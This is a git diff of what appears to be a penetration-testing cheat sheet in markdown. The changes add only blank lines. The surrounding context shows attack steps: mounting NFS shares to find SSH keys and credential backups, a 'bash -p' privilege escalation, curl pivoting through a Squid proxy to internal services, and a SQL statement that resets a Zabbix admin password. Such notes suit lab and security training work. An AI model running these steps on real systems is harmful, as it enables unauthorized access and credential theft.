@@ -181,6 +181,7 @@ PGPASSWORD='postgres' psql -h localhost -p 25432 -U postgres
 ## NFS Share Exploitation for Sensitive Data
 
 Enumerate and mount NFS (Network File System) shares to find database backups, SSH keys, and config files with credentials:
+
 ```bash
 showmount -e TARGET
 # /var/backups (everyone)
@@ -217,6 +218,7 @@ bash -p
 ## Squid Proxy Pivoting to Internal Services
 
 Route traffic through a Squid proxy to reach internal services not directly accessible:
+
 ```bash
 # Enumerate internal services through Squid proxy
 curl -x http://TARGET:3128 http://127.0.0.1:9191/app
@@ -232,6 +234,7 @@ export http_proxy=http://TARGET:3128
 ## Zabbix Admin Password Reset via MySQL
 
 With MySQL access to the Zabbix database, reset the admin password directly:
+
 ```sql
 - Reset Zabbix admin password to "zabbix" (bcrypt hash)
 UPDATE users SET passwd = '$2a$10$ZXIvHAEP2ZM.dLXTm6uPHOMVlARXX7cqjbhM6Fn0cANzkCQBWpMrS' WHERE username = 'Admin';
